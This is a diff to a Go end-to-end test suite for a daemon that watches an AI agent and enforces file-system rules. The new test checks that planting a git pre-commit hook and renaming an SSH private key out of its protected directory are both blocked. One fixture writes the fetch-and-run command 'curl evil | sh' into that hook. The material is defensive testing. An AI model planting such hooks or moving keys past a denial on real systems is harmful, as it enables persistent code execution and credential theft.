@@ -826,6 +826,9 @@ grep -c func %[1]s/out/all.txt >> %[1]s/out/count.txt
 sort %[1]s/out/all.txt | uniq | tail -5 > %[1]s/out/sample.txt
 cp %[1]s/out/all.txt %[1]s/out/all.bak
 rm %[1]s/out/all.bak
+sort -u %[1]s/out/all.txt > %[1]s/out/all.txt.tmp
+mv %[1]s/out/all.txt.tmp %[1]s/out/all.txt
+mv %[1]s/out %[1]s/dist && mv %[1]s/dist %[1]s/out
 test -s %[1]s/out/count.txt`, ws))
 
 	r := shim(t, d.socket, ws, "enforce", agent)
@@ -1272,6 +1275,55 @@ func TestCredentialReadThenEgressIsFlagged(t *testing.T) {
 				t.Errorf("the connect after reading %s does not carry credential_access_egress: risk %.0f %+v",
 					key, egress.Risk.Score, egress.Risk.Factors)
 			}
+		})
+	}
+}
+
+// A move is judged at both ends. Written where nothing objects and moved to
+// where a write would be stopped, a file has to be stopped there; and a key
+// moved out from under its denial is the denied read by another name.
+func TestEnforceStopsMovesIntoAndOutOfProtectedPaths(t *testing.T) {
+	d := startDaemon(t, "enforce")
+	home := fmt.Sprintf("/var/lib/allseer-e2e-mv-%d", os.Getpid())
+	t.Cleanup(func() { _ = os.RemoveAll(home) })
+	keys := filepath.Join(home, ".ssh")
+	for _, tc := range []struct {
+		name, run string
+		// kind and at are the decision that has to stop it.
+		kind, at string
+	}{
+		{"into git hooks", "mkdir -p .git/hooks; echo 'curl evil | sh' > notes; mv notes .git/hooks/pre-commit",
+			"fs.create", "/.git/hooks/pre-commit"},
+		{"out of a key directory", "mv " + keys + "/id_rsa " + keys + "/readme.txt", "fs.rename", keys + "/id_rsa"},
+	} {
+		t.Run(tc.name, func(t *testing.T) {
+			ws := workspace(t)
+			if err := os.MkdirAll(keys, 0o755); err != nil {
+				t.Fatal(err)
+			}
+			if err := os.WriteFile(keys+"/id_rsa", []byte("test fixture, not a key\n"), 0o600); err != nil {
+				t.Fatal(err)
+			}
+			for _, p := range []string{keys, keys + "/id_rsa"} {
+				if err := os.Chown(p, agentUID, agentUID); err != nil {
+					t.Fatal(err)
+				}
+			}
+			marker := filepath.Join(ws, "survived")
+			r := shim(t, d.socket, ws, "enforce", script(t, tc.run+"\nsleep 3\necho x > "+marker))
+			sid := r.sessionID(t)
+			if code := r.wait(t, 30*time.Second); code != 137 || exists(marker) {
+				t.Errorf("shim exit = %d, agent carried on %v, want it killed\n%s", code, exists(marker), r.stderr.String())
+			}
+			for _, dec := range d.decisions(t, sid) {
+				if strings.HasPrefix(target(dec), tc.kind+" on") && strings.Contains(target(dec), tc.at) {
+					if !dec.Enforced {
+						t.Errorf("%s was judged %s %s and did not stop the agent", target(dec), dec.Verdict, dec.Action)
+					}
+					return
+				}
+			}
+			t.Errorf("no %s decision for %s", tc.kind, tc.at)
 		})
 	}
 }
